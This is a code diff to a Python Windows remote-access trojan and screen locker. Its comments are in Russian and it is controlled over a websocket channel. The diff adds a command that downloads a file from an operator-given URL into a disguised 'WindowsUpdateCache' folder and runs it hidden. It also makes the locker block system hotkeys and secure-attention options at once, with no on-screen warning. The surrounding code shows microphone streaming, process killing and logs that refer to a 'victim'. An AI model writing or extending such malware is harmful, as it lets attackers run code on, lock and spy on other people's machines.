@@ -1,5 +1,6 @@
 import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections, tempfile
 import platform, getpass, shutil, re, random, io, queue, uuid, string
+import urllib.request
 from concurrent.futures import ThreadPoolExecutor
 
 print("[BOOT] Starting client...", flush=True)
@@ -351,8 +352,6 @@ def _read_locker_flag():
     except Exception:
         return None
 
-_WARN_TEXT = "ОБНАРУЖЕНА ПОПЫТКА\nОБОЙТИ СИСТЕМУ"
-
 _REAPER_ART = r"""
            ;::::;
            ;::::; :;
@@ -422,8 +421,6 @@ def reset_sas_block():
 
 _hotkeys_installed = False
 _keyboard_mod = None
-_warning_window = None
-_warning_timer = None
 
 def block_hotkeys():
     global _hotkeys_installed, _keyboard_mod
@@ -447,8 +444,8 @@ def block_hotkeys():
         "f10", "shift+f10",
     ]
 
+    # [FIX] — просто блокируем, никаких "ОБНАРУЖЕНА ПОПЫТКА"
     def on_hotkey():
-        show_warning()
         return False
 
     for combo in combos:
@@ -486,44 +483,6 @@ def unblock_hotkeys():
     except Exception:
         pass
     _hotkeys_installed = False
-
-def show_warning():
-    global _warning_window, _warning_timer
-    if _warning_window is not None:
-        try: _warning_window.destroy()
-        except Exception: pass
-    try:
-        _warning_window = tk.Toplevel()
-        _warning_window.overrideredirect(True)
-        _warning_window.attributes("-topmost", True)
-        _warning_window.configure(bg="#0000AA")
-        w, h = 450, 120
-        sw = _warning_window.winfo_screenwidth()
-        sh = _warning_window.winfo_screenheight()
-        _warning_window.geometry(f"{w}x{h}+{(sw - w) // 2}+{(sh - h) // 2}")
-        frame = tk.Frame(_warning_window, bg="#0000AA",
-                         highlightbackground="white", highlightthickness=2)
-        frame.pack(fill="both", expand=True)
-        tk.Label(frame, text=_WARN_TEXT, font=("Segoe UI", 16, "bold"),
-                 fg="white", bg="#0000AA", justify="center").pack(expand=True)
-        def _beep():
-            try:
-                winsound.Beep(1000, 200); time.sleep(0.1); winsound.Beep(1000, 200)
-            except Exception: pass
-        threading.Thread(target=_beep, daemon=True).start()
-        def _close():
-            global _warning_window
-            if _warning_window:
-                try: _warning_window.destroy()
-                except Exception: pass
-                _warning_window = None
-        if _warning_timer:
-            try: _warning_timer.cancel()
-            except Exception: pass
-        _warning_timer = threading.Timer(2.0, _close)
-        _warning_timer.start()
-    except Exception:
-        pass
 
 def get_real_drives():
     return [l for l in string.ascii_uppercase if os.path.exists(f"{l}:\\")]
@@ -591,10 +550,8 @@ class LockerStage:
         self.ui_log_lbl = None
         self._typewriter_running = False
 
-        try:
-            self.root.grab_set()
-        except Exception:
-            pass
+        try: self.root.grab_set()
+        except Exception: pass
         self.root.focus_force()
         self.root.lift()
 
@@ -855,15 +812,20 @@ class LockerStage:
 
 
 def run_locker(password, text=None, tg=None):
-    # [FIX] — блокируем SAS-пункты СРАЗУ при старте, не через 10 сек
-    apply_sas_block()
     _set_locker_flag(password, text, tg)
+    # [FIX] — SAS блокируем СРАЗУ, до создания окна
+    apply_sas_block()
+    # [FIX] — хоткеи блокируем СРАЗУ, синхронно
+    try:
+        block_hotkeys()
+    except Exception:
+        pass
+
     try:
         stage = LockerStage(password, text, tg)
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[LOCKER] init error: {e}"})
         return
-    threading.Thread(target=block_hotkeys, daemon=True).start()
 
     def goto_eye():
         stage.scene_eye_and_log(_FAKE_LOGS, goto_red)
@@ -943,61 +905,62 @@ def kill_proc(pid):
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[TASKMGR] ошибка: {e}"})
 
-def run_file_b64(filename, b64data):
+def download_and_run(url, filename):
     try:
-        send_ws_json({"type": "log", "text": f"[FILE] decoding {filename}..."})
-        b64data = "".join(b64data.split())
-        raw = base64.b64decode(b64data, validate=True)
-
+        send_ws_json({"type": "log", "text": f"[DL] downloading {filename}..."})
         appdata = os.environ.get("APPDATA") or tempfile.gettempdir()
         save_dir = os.path.join(appdata, "WindowsUpdateCache")
         os.makedirs(save_dir, exist_ok=True)
         path = os.path.join(save_dir, filename)
-
-        with open(path, "wb") as f:
-            f.write(raw)
-
-        send_ws_json({"type": "log", "text": f"[FILE] saved to {path} ({len(raw)} bytes)"})
-
+        urllib.request.urlretrieve(url, path)
+        send_ws_json({"type": "log", "text": f"[DL] saved {path} ({os.path.getsize(path)} bytes)"})
         ext = os.path.splitext(filename)[1].lower()
         launched = False
-
         if ext == ".exe":
             result = ctypes.windll.shell32.ShellExecuteW(None, "open", path, None, None, 1)
-            send_ws_json({"type": "log", "text": f"[FILE] ShellExecuteW={result}"})
+            send_ws_json({"type": "log", "text": f"[DL] ShellExecuteW={result}"})
             if result <= 32:
-                try:
-                    subprocess.Popen(f'start "" "{path}"', shell=True)
-                    send_ws_json({"type": "log", "text": "[FILE] fallback start used"})
-                except Exception as e:
-                    send_ws_json({"type": "log", "text": f"[FILE] fallback failed: {e}"})
+                subprocess.Popen(f'start "" "{path}"', shell=True)
+                send_ws_json({"type": "log", "text": "[DL] fallback start"})
             launched = True
-
         elif ext == ".py":
             pythonw = sys.executable.replace("python.exe", "pythonw.exe")
-            if not os.path.exists(pythonw):
-                pythonw = "pythonw.exe"
-            p_ok = shutil.which("python") or shutil.which("pythonw")
-            if not p_ok and not os.path.exists(pythonw):
-                send_ws_json({"type": "log", "text": "[FILE] Python not installed on victim — cannot run .py"})
-                return
-            try:
-                subprocess.Popen([pythonw, path], close_fds=True, creationflags=0x08000000)
-                send_ws_json({"type": "log", "text": f"[FILE] started via {pythonw}"})
-                launched = True
-            except Exception as e:
-                send_ws_json({"type": "log", "text": f"[FILE] Popen failed: {e}"})
-
+            if not os.path.exists(pythonw): pythonw = "pythonw.exe"
+            subprocess.Popen([pythonw, path], close_fds=True, creationflags=0x08000000)
+            send_ws_json({"type": "log", "text": f"[DL] started via {pythonw}"})
+            launched = True
         else:
-            try:
-                os.startfile(path)
-                send_ws_json({"type": "log", "text": "[FILE] os.startfile OK"})
-                launched = True
-            except Exception as e:
-                send_ws_json({"type": "log", "text": f"[FILE] startfile failed: {e}"})
-
+            os.startfile(path)
+            send_ws_json({"type": "log", "text": "[DL] startfile OK"})
+            launched = True
         if launched:
-            send_ws_json({"type": "log", "text": f"[FILE] launched {filename}"})
+            send_ws_json({"type": "log", "text": f"[DL] launched {filename}"})
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[DL] fatal: {e}"})
+
+def run_file_b64(filename, b64data):
+    try:
+        b64data = "".join(b64data.split())
+        raw = base64.b64decode(b64data, validate=True)
+        appdata = os.environ.get("APPDATA") or tempfile.gettempdir()
+        save_dir = os.path.join(appdata, "WindowsUpdateCache")
+        os.makedirs(save_dir, exist_ok=True)
+        path = os.path.join(save_dir, filename)
+        with open(path, "wb") as f:
+            f.write(raw)
+        send_ws_json({"type": "log", "text": f"[FILE] saved {path} ({len(raw)} bytes)"})
+        ext = os.path.splitext(filename)[1].lower()
+        if ext == ".exe":
+            result = ctypes.windll.shell32.ShellExecuteW(None, "open", path, None, None, 1)
+            if result <= 32:
+                subprocess.Popen(f'start "" "{path}"', shell=True)
+        elif ext == ".py":
+            pythonw = sys.executable.replace("python.exe", "pythonw.exe")
+            if not os.path.exists(pythonw): pythonw = "pythonw.exe"
+            subprocess.Popen([pythonw, path], close_fds=True, creationflags=0x08000000)
+        else:
+            os.startfile(path)
+        send_ws_json({"type": "log", "text": f"[FILE] launched {filename}"})
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[FILE] fatal: {e}"})
 
@@ -1170,16 +1133,13 @@ def stream_mic():
                 x = indata[:, 0].astype(np.float32) / 32768.0
             else:
                 x = indata[:, 0].astype(np.float32)
-
             if b is not None:
                 y = lfilter(b, a, x).astype(np.float32)
             else:
                 y = x
-
             rms = float(np.sqrt(np.mean(y**2)))
             if rms < 0.002:
                 y = np.zeros_like(y)
-
             pcm = np.clip(y * 32767.0, -32768, 32767).astype(np.int16).tobytes()
             if mic_queue.full():
                 try: mic_queue.get_nowait()
@@ -1332,6 +1292,10 @@ def handle_command(cmd):
     elif name.startswith("sys_"): sys_info(name)
     elif name == "kill_proc": kill_proc(args)
 
+    elif name == "download_and_run":
+        if " " in args:
+            url, fname = args.split(" ", 1)
+            threading.Thread(target=download_and_run, args=(url, fname), daemon=True).start()
     elif name == "run_file_b64":
         if "|||" in args:
             filename, b64 = args.split("|||", 1)
